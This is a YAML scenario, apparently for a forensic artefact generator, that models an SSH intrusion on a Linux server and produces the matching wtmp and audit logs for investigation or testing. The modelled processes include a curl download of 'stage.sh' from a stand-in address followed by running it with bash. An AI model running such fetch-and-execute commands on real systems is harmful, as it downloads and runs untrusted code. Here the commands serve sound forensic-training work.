@@ -1,0 +1,81 @@
+# One Linux server, declared once: an operator's SSH session and the
+# programs it ran. wtmp and audit.log name the logon and the processes by
+# id, and fsagen fills in what each records from the model: the login
+# record's terminal, origin and process id; the audit events' sshd process,
+# session, user ids, and each program's process id, parent, arguments and
+# working directory. The boot record is the host's boot and kernel.
+# host.json, beside the output, lists the model and each value an artefact
+# took from it.
+#
+# The output is the server's root file system.
+start: "2026-03-11T22:00:00Z"
+
+host:
+  os: linux
+  name: web-01
+  boot: -3h
+  users:
+    - name: operator
+  logons:
+    - id: ssh-in
+      user: operator
+      type: ssh
+      source: 203.0.113.45
+      start: 5m
+      end: 40m
+  processes:
+    - id: recon
+      image: /usr/bin/id
+      argv: [id]
+      logon: ssh-in
+      start: 6m
+      exit: 6m1s
+    - id: fetch
+      image: /usr/bin/curl
+      argv: [curl, -sO, "http://203.0.113.45/stage.sh"]
+      logon: ssh-in
+      start: 8m
+      exit: 8m3s
+    - id: stage
+      image: /usr/bin/bash
+      argv: [bash, stage.sh]
+      logon: ssh-in
+      start: 9m
+      exit: 12m
+
+actors:
+  - name: system
+    base: var/log
+
+steps:
+  - actor: system
+    offset: 45m
+    actions:
+      - action: create
+        path: wtmp
+        utmp:
+          records:
+            - type: boot
+            - type: login
+              logon: ssh-in
+            - type: logout
+              logon: ssh-in
+      - action: create
+        path: audit/audit.log
+        mitre: [T1105]
+        auditd:
+          events:
+            - type: auth
+              logon: ssh-in
+              time: "2026-03-11T22:04:58Z"
+            - type: login
+              logon: ssh-in
+            - type: session_start
+              logon: ssh-in
+              time: "2026-03-11T22:05:00.4Z"
+            - type: execve
+              process: recon
+            - type: execve
+              process: fetch
+            - type: execve
+              process: stage
